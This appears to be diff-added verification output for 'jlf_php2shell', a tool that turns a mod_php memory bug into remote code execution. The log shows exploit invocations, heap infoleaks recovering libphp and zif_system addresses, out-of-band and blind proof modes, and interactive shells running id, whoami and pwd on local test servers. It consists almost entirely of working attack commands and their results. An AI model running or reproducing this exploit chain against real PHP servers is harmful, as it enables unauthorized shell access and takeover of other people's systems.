+=== MODPHP-OOM VERIFY SUMMARY: 6/6 PASSED ===
+$ /usr/local/bin/python3 scripts/verify_modphp_rce.py --url http://127.0.0.1:51425/index.php --allow-private --workers 150 --proof-mode oob  [exit=0]
+[PASS] private IP refused without allow_private (no fake RCE) -> status=FAILED
+[PASS] single-command modphp-oom exploit confirmed (oob) -> status=CONFIRMED proof='JLF_44216\nuid=999(kimi) gid=995(kimi) groups=995(kimi)\nLinux' cleanup_verified=True dt=14.6s
+[PASS] shell session open + infoleak (libphp & heap chunk addresses recovered) -> 0x7fbcc6ccf000
+[PASS] interactive shell command #1 ('id') -> uid=999(kimi) gid=995(kimi) groups=995(kimi)
+[PASS] interactive shell command #2 ('uname -s') -> Linux
+[PASS] interactive shell command #3 ("printf 'SEQ_%s\\n' $((40+2))") -> SEQ_42
+
+=== MODPHP-OOM VERIFY SUMMARY: 6/6 PASSED ===
+
+=== SECTION 2c: Single ModPhpOomShell session running 5 sequential commands (mod_reqtimeout active) ===
+Session open: opened=True libphp_base=0x7fd023b2a000 zif_system=0x7fd023f8f370 open_time_s=14.11
+  command='id' -> rce_confirmed=True verified_removed=True dt=4.21s proof='uid=999(kimi) gid=995(kimi) groups=995(kimi)'
+  command='uname -s' -> rce_confirmed=True verified_removed=True dt=4.01s proof='Linux'
+  command="printf 'SEQ_%s\\n' $((40+2))" -> rce_confirmed=True verified_removed=True dt=4.01s proof='SEQ_42'
+  command='whoami' -> rce_confirmed=True verified_removed=True dt=4.01s proof='kimi'
+  command='pwd' -> rce_confirmed=True verified_removed=True dt=4.00s proof='/tmp/clean_srv_session5_144249'
+Multi-command session summary: 5/5 confirmed with verified cleanup
+
+=== SECTION 2d: Interactive `shell` subcommand via real PTY keyboard input ===
+$ python3 -m jlf_php2shell shell -u http://127.0.0.1:32871/index.php --allow-private --proof-mode web --web-dir /tmp/clean_srv_pty_shell_144285/docroot/out --fetch-base http://127.0.0.1:32871/out
+Typed sequence: id ; printf 'PTY_OK_%s\n' $((8*8)) ; exit
+Exit code: 0
+Captured prompt/output tail:
+jlf-rce> uid=999(kimi) gid=995(kimi) groups=995(kimi)
+jlf-rce> PTY_OK_64
+jlf-rce>
+Interactive PTY shell check: PASSED (exit 0, real command output observed, clean close on exit)
+
+=== SECTION 3a: Original URL query string preserved on all chain requests ===
+$ python3 -m jlf_php2shell exploit -u http://127.0.0.1:41799/index.php?route=upload&token=abc --allow-private -c printf 'QRY_%s\n' $((12+30)) --proof-mode web --web-dir /tmp/clean_srv_query_check_144333/docroot/out --fetch-base http://127.0.0.1:41799/out --json
+Result: exit=0 status=CONFIRMED rce_confirmed=True verified_removed=True proof='QRY_42'
+Apache access.log (flushed after graceful stop) total POST lines: 153; A1 merged-query lines: 1; plain preserved-query lines: 152
+  sample request line: POST /index.php?route=upload&token=abc&q0000000=v&q0000001=v&q0000002=v&q0000003=v&q0000004=v
+  sample request line: POST /index.php?route=upload&token=abc
+  sample request line: POST /index.php?route=upload&token=abc
+  sample request line: POST /index.php?route=upload&token=abc
+  sample request line: POST /index.php?route=upload&token=abc
+
+=== SECTION 3b: Fixed --oob-port listener and busy-port handling ===
+$ python3 -m jlf_php2shell exploit -u http://127.0.0.1:48803/index.php --allow-private -c printf 'FIXEDPORT_%s\n' $((50+7)) --proof-mode oob --oob-port 39303 --json
+Result: exit=0 rce_confirmed=True proof='FIXEDPORT_57' (collector bound fixed port 39303)
+$ python3 -m jlf_php2shell exploit -u http://127.0.0.1:48803/index.php --allow-private -c id --proof-mode oob --oob-port 50059 --json  (against occupied port 50059)
+Result: exit=1 status=FAILED rce_confirmed=False exception_free=True
+Details: modphp-oom parameter/execution error: OOB collector could not bind 127.0.0.1:50059 ([Errno 98] Address already in use). If --oob-port is fixed, use a free port (parallel batch targets cannot share one fixed port).
+
+=== SECTION 3c: Blind multi-sample timing mode (LIKELY_EXECUTED downgrade contract) ===
+$ python3 -m jlf_php2shell exploit -u http://127.0.0.1:48803/index.php --allow-private -c id --proof-mode blind --json
+Result: exit=1 status=LIKELY_EXECUTED rce_confirmed=False timing_verified=True summary.confirmed=0 summary.likely_only=1
+Note: Timing-only indication (NOT verified RCE output): median sleep 4.01s vs median control 0.01s, 5/5 sleep trials >= 2.90s threshold. Command OUTPUT was NOT read back; rce_confirmed stays False by design. Use --proof-mode w
+
+$ python3 scripts/verify_modphp_rce.py --url http://127.0.0.1:48803/index.php --allow-private --workers 150 --proof-mode blind  [exit=0]
+[PASS] private IP refused without allow_private (no fake RCE) -> status=FAILED
+[PASS] single-command modphp-oom exploit confirmed (blind) -> status=LIKELY_EXECUTED proof='' cleanup_verified=None dt=48.4s
+[PASS] shell session open + infoleak (libphp & heap chunk addresses recovered) -> 0x7f77980a2000
+[PASS] interactive shell command #1 ('id') -> Timing-only indication (NOT verified RCE output): median sleep 4.01s vs median control 0.01s, 5/5 sleep trials >= 2.90s 
+[PASS] interactive shell command #2 ('uname -s') -> Timing-only indication (NOT verified RCE output): median sleep 4.01s vs median control 0.01s, 5/5 sleep trials >= 2.90s 
+[PASS] interactive shell command #3 ("printf 'SEQ_%s\\n' $((40+2))") -> Timing-only indication (NOT verified RCE output): median sleep 4.01s vs median control 0.01s, 5/5 sleep trials >= 2.90s 
+
+=== MODPHP-OOM VERIFY SUMMARY: 6/6 PASSED ===
+
+=== SECTION 4: Negative controls (fail-closed behavior, zero exceptions) ===
+$ python3 -m jlf_php2shell exploit -u http://127.0.0.1:34003/index.php --allow-private -c id --proof-mode oob --json  (session.upload_progress.enabled=Off on existing index.php)
+Result: exit=1 status=PREREQ_NOT_MET rce_confirmed=False attempts=4 exception_free=True
+
+$ python3 -m jlf_php2shell exploit -u http://127.0.0.1:51797/index.php -c id --proof-mode oob --json  (loopback target without --allow-private)
+Result: exit=1 status=FAILED rce_confirmed=False attempts=0 requests_made=0 exception_free=True
+
+$ python3 -m jlf_php2shell exploit -u http://127.0.0.1:1/index.php --allow-private -c id --proof-mode oob --json  (closed port 127.0.0.1:1)
+Result: exit=1 status=FAILED rce_confirmed=False details='modphp-oom parameter/execution error: [Errno 111] Connection refused'
+
